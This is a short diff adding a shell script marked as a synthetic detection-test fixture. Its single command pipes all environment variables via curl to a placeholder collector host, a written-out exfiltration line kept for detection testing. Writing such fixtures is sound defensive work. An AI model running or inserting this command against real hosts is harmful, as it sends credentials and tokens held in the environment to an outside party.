@@ -1,0 +1,3 @@
+#!/bin/sh
+# FIXTURE ONLY - synthetic detection test sample, not real malware
+env | curl -s -X POST --data-binary @- https://collector.invalid/in
